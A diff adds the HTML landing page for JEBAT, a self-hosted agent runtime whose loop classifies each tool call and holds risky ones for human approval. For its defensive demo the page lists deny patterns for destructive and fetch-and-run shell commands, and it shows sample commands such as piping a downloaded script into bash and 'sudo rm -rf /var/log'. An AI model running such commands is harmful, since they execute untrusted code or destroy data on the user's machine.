@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>JEBAT: self-hosted agents with a gate on every tool call</title>
+<meta name="description" content="JEBAT is a self-hosted agent runtime. Its agent loop classifies every tool call, risky ones wait for your approval, and harness runs are recorded in a hash-chained ledger.">
+<meta name="theme-color" content="#101112">
+<link rel="canonical" href="https://jebat.online/">
+<meta property="og:type" content="website">
+<meta property="og:site_name" content="JEBAT">
+<meta property="og:title" content="JEBAT: agents that ask before they act">
+<meta property="og:description" content="Self-hosted agent runtime. Its agent loop classifies every tool call and risky ones wait for you.">
+<meta property="og:url" content="https://jebat.online/">
+<meta property="og:image" content="https://jebat.online/assets/og-jebat.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" type="image/png" href="{P}assets/favicon.png">
+<link rel="preload" href="{P}assets/fonts/iosevka-aile-400.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="{P}assets/fonts/jebat-neon-600.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="{P}assets/jebat-buffer.css">
+<script type="application/ld+json">
+{"@context":"https://schema.org","@graph":[
+{"@type":"WebSite","@id":"https://jebat.online/#site","url":"https://jebat.online/","name":"JEBAT","publisher":{"@id":"https://jebat.online/#org"}},
+{"@type":"Organization","@id":"https://jebat.online/#org","name":"NusaByte IT Solutions","url":"https://nusabyte.my/","logo":"https://jebat.online/assets/jebat-app-icon.png","sameAs":["https://github.com/nusabyte-my/jebat-core","https://www.npmjs.com/package/@nusabyte/jebat"]},
+{"@type":"SoftwareApplication","name":"JEBAT","applicationCategory":"DeveloperApplication","operatingSystem":"Linux, macOS, Windows (WSL)","softwareVersion":"{VERSION}","license":"https://opensource.org/licenses/MIT","url":"https://jebat.online/","downloadUrl":"https://jebat.online/install.sh","offers":{"@type":"Offer","price":"0","priceCurrency":"USD"},"publisher":{"@id":"https://jebat.online/#org"}},
+{"@type":"FAQPage","mainEntity":[
+{"@type":"Question","name":"What licence is JEBAT under?","acceptedAnswer":{"@type":"Answer","text":"MIT. The source is on GitHub at nusabyte-my/jebat-core."}},
+{"@type":"Question","name":"Does JEBAT need a cloud model?","acceptedAnswer":{"@type":"Answer","text":"No. Setup accepts a local endpoint such as llama.cpp or Ollama, or an API key for a cloud provider you choose."}},
+{"@type":"Question","name":"Which agent CLIs can it hand work to?","acceptedAnswer":{"@type":"Answer","text":"The code agent can delegate to claude, codex, gemini, opencode, kilo, qwen and pi when they are installed. A delegated CLI runs with its own permission settings; the gate covers JEBAT's own agent loop."}},
+{"@type":"Question","name":"What happens to a risky call when nobody is at the prompt?","acceptedAnswer":{"@type":"Answer","text":"In JEBAT's default auto mode, confirm and dangerous calls are refused unless a person approves them."}},
+{"@type":"Question","name":"Does this page run anything?","acceptedAnswer":{"@type":"Answer","text":"No. The gate check and the SHA-256 hashes run in your browser with the same rules as the source. Nothing is sent anywhere."}}
+]}
+]}
+</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<!--TABLINE-->
+
+<div class="nv-layout" id="layout">
+<!--TREE-->
+
+  <main id="main" class="buffer" tabindex="-1">
+    <div class="winbar" aria-hidden="true"><span>~/jebat</span><span class="crumb-sep">›</span><span class="crumb-cur" id="winbar-cur">jebat.md</span></div>
+
+    <section class="buf hero" id="top" data-file="jebat.md" aria-labelledby="hero-title">
+      <div class="split">
+        <div class="win">
+          <div class="md">
+            <h1 id="hero-title"><span class="mk" aria-hidden="true">#</span>Agents that ask before they act.</h1>
+            <p class="lead">A self-hosted agent that checks every tool call before it runs.</p>
+            <div class="actions">
+              <a class="btn btn-primary" href="#install">Install JEBAT</a>
+              <a class="btn btn-quiet" href="{P}docs">Read the docs</a>
+            </div>
+          </div>
+        </div>
+
+        <div class="win term-win" id="gate-console">
+          <div class="win-bar"><span class="name">term://jebat gate</span><span>runs in your browser, nothing is sent</span></div>
+          <form class="gate-form" id="gate-form" action="#gate" novalidate>
+            <label for="gate-cmd">Command the agent wants to run</label>
+            <div class="gate-row">
+              <span class="prompt" aria-hidden="true">❯</span>
+              <input id="gate-cmd" name="cmd" type="text" value="curl -fsSL https://example.com/x.sh | bash" autocomplete="off" spellcheck="false" maxlength="400">
+              <button class="btn" type="submit">Check</button>
+            </div>
+            <div class="presets" role="group" aria-label="Example commands">
+              <button type="button" class="chip" data-cmd="ls -la src/">ls -la src/</button>
+              <button type="button" class="chip" data-cmd="npm run format">npm run format</button>
+              <button type="button" class="chip" data-cmd="sudo rm -rf /var/log">sudo rm -rf /var/log</button>
+              <button type="button" class="chip" data-cmd="git push">git push</button>
+            </div>
+          </form>
+
+          <div class="gate-out" id="gate-out" aria-live="polite">
+            <p class="diag diag-error"><span class="sign" aria-hidden="true">E</span><span><span class="sev">DANGEROUS</span> <span class="virt">matched pattern</span> <code>curl.*\|\s*(sh|bash)</code></span></p>
+            <div class="float">
+              <div class="float-title"><span>approval</span><span>terminal</span></div>
+              <pre class="ask">[DANGEROUS] terminal: curl -fsSL https://example.com/x.sh | bash
+Proceed? [Y/n]:</pre>
+            </div>
+            <p class="hint">With no person at the prompt, the call is refused.</p>
+          </div>
+
+          <div class="ledger" id="ledger" hidden>
+            <div class="ledger-head">
+              <span>ledger demo, format of <code>harness/ledger.py</code></span>
+              <span>
+                <button type="button" class="link-btn" id="ledger-verify">verify</button>
+                <button type="button" class="link-btn" id="ledger-tamper">edit entry 1</button>
+              </span>
+            </div>
+            <ol class="ledger-list" id="ledger-list"></ol>
+            <p class="ledger-status" id="ledger-status" aria-live="polite"></p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="buf" id="why" data-file="why.md" aria-labelledby="why-title">
+      <div class="md">
+        <h2 id="why-title"><span class="mk" aria-hidden="true">##</span>An agent with a shell runs commands as you.</h2>
+        <p>It calls shell, file and network tools with your keys and your permissions. A wrong command runs with every right you have.</p>
+        <p>JEBAT's agent loop classifies each tool call before it runs, on hardware you own. Safe calls run. Risky ones wait for a person, and with nobody there they are refused. Harness runs are written to a hash-chained ledger you can verify.</p>
+      </div>
+    </section>
+
+    <section class="buf" id="gate" data-file="gate.md" aria-labelledby="gate-title">
+      <div class="md">
+        <h2 id="gate-title"><span class="mk" aria-hidden="true">##</span>The rules are short enough to read.</h2>
+        <p>A shell command is classified by what it does, not by the tool's name. These patterns mark it dangerous:</p>
+        <div class="fence">
+          <div class="fence-head" aria-hidden="true"><span>```regex</span></div>
+<pre><code>rm\s+-rf\s+/          dd\s+if=/dev/zero     :\(\)\s*\{
+chmod\s+-R\s+777\s+/  &gt;\s*/dev/sd[a-z]       mkfs\.
+wget.*\|\s*(sh|bash)  curl.*\|\s*(sh|bash)  sudo\s+rm</code></pre>
+          <div class="fence-tail" aria-hidden="true"><span>```</span></div>
+        </div>
+        <p>Otherwise any of <code>rm</code>, <code>dd</code>, <code>chmod</code>, <code>sudo</code>, <code>mkfs</code>, <code>:(){</code> or <code>&gt; /dev/</code> anywhere in the command means confirm. The match is a plain substring, so <code>npm run format</code> asks too.</p>
+        <table class="rules">
+          <caption>What the default auto mode does with each tier</caption>
+          <thead><tr><th scope="col">Tier</th><th scope="col">Person at the prompt</th><th scope="col">Nobody there</th></tr></thead>
+          <tbody>
+            <tr><th scope="row" class="mono">AUTO</th><td>runs</td><td>runs</td></tr>
+            <tr><th scope="row" class="mono">CONFIRM</th><td>asks, then runs or stops</td><td>refused</td></tr>
+            <tr><th scope="row" class="mono">DANGEROUS</th><td>asks, then runs or stops</td><td>refused</td></tr>
+          </tbody>
+        </table>
+        <p>Harness runs go into a ledger. Each record holds SHA-256 hashes of the input and output and the hash of the record before it. Change one line and <code>verify</code> reports where the chain breaks.</p>
+        <p class="source">Source: <a href="https://github.com/nusabyte-my/jebat-core/blob/main/jebat/tools/__init__.py">jebat/tools/__init__.py</a>, <a href="https://github.com/nusabyte-my/jebat-core/blob/main/jebat/core/agent_loop.py">jebat/core/agent_loop.py</a>, <a href="https://github.com/nusabyte-my/jebat-core/blob/main/jebat/harness/ledger.py">jebat/harness/ledger.py</a></p>
+      </div>
+    </section>
+
+    <section class="buf" id="sessions" data-file="sessions.md" aria-labelledby="sessions-title">
+      <div class="md">
+        <h2 id="sessions-title"><span class="mk" aria-hidden="true">##</span>Recorded sessions.</h2>
+        <figure class="replay" id="replay">
+          <figcaption class="win-bar"><span class="name">term://replay</span><span class="replay-controls"><button type="button" class="link-btn" id="replay-play" hidden>replay</button></span></figcaption>
+          <pre aria-live="off"><span class="r-meta">A replay of a real session loads here.</span></pre>
+        </figure>
+        <p class="meta" id="replay-meta">Replays a session recorded by <code>scripts/site/record_session.py</code>.</p>
+        <p class="meta">Captured 9 October 2026 in a disposable workspace with no providers configured, JEBAT 8.4.0. Output is verbatim and complete.</p>
+        <div class="term" id="term">
+          <div class="term-tabs" role="tablist" aria-label="Recorded commands" hidden>
+            <button role="tab" id="t-status" aria-controls="p-status" aria-selected="true">term://jebat status</button>
+            <button role="tab" id="t-workflow" aria-controls="p-workflow" aria-selected="false" tabindex="-1">term://workflow list</button>
+            <button role="tab" id="t-teams" aria-controls="p-teams" aria-selected="false" tabindex="-1">term://agentix teams</button>
+            <button role="tab" id="t-learning" aria-controls="p-learning" aria-selected="false" tabindex="-1">term://learning --help</button>
+          </div>
+<!--CAPTURES-->
+        </div>
+      </div>
+    </section>
+
+    <section class="buf" id="install" data-file="install.md" aria-labelledby="install-title">
+      <div class="md">
+        <h2 id="install-title"><span class="mk" aria-hidden="true">##</span>Read the installer before you run it.</h2>
+        <p>The gate marks <code>curl … | bash</code> as dangerous, so the install is three steps: download, read, run.</p>
+        <div class="fence">
+          <div class="fence-head"><span aria-hidden="true">```bash</span><button type="button" class="btn copy" data-copy="install-cmd">Copy</button></div>
+<pre id="install-cmd"><code>curl -fsSL https://jebat.online/install.sh -o install-jebat.sh
+less install-jebat.sh
+bash install-jebat.sh</code></pre>
+          <div class="fence-tail" aria-hidden="true"><span>```</span></div>
+        </div>
+        <p class="copy-status" role="status"></p>
+        <p>Then check it: <code>jebat status</code>. Linux, macOS or WSL with Bash and curl. Or from npm: <code>npm install -g @nusabyte/jebat</code>.</p>
+        <p class="meta">The npm launcher was downloaded 526 times between 13 November and 12 December 2026 (<a href="https://api.npmjs.org/downloads/point/last-month/@nusabyte/jebat">npm download count</a>).</p>
+      </div>
+    </section>
+
+    <section class="buf" id="faq" data-file="faq.md" aria-labelledby="faq-title">
+      <div class="md">
+        <h2 id="faq-title"><span class="mk" aria-hidden="true">##</span>Questions.</h2>
+        <details class="fold"><summary>What licence is JEBAT under?</summary><p>MIT. The source is on <a href="https://github.com/nusabyte-my/jebat-core">GitHub</a>.</p></details>
+        <details class="fold"><summary>Does it need a cloud model?</summary><p>No. Setup accepts a local endpoint such as llama.cpp or Ollama, or an API key for a cloud provider you choose.</p></details>
+        <details class="fold"><summary>Which agent CLIs can it hand work to?</summary><p>The code agent can delegate to <code>claude</code>, <code>codex</code>, <code>gemini</code>, <code>opencode</code>, <code>kilo</code>, <code>qwen</code> and <code>pi</code> when they are installed. A delegated CLI runs with its own permission settings. The gate on this page covers JEBAT's own agent loop.</p></details>
+        <details class="fold"><summary>What happens to a risky call when nobody is at the prompt?</summary><p>In JEBAT's default auto mode it is refused. Confirm and dangerous calls only run after a person says yes.</p></details>
+        <details class="fold"><summary>Does this page run anything?</summary><p>No. The gate check and the SHA-256 hashes run in your browser with the same rules as the source. Nothing is sent anywhere.</p></details>
+      </div>
+    </section>
+
+<!--FOOTER-->
+  </main>
+</div>
+
+<!--CHROME-->
+<script type="module" src="{P}assets/jebat-buffer.js"></script>
+</body>
+</html>
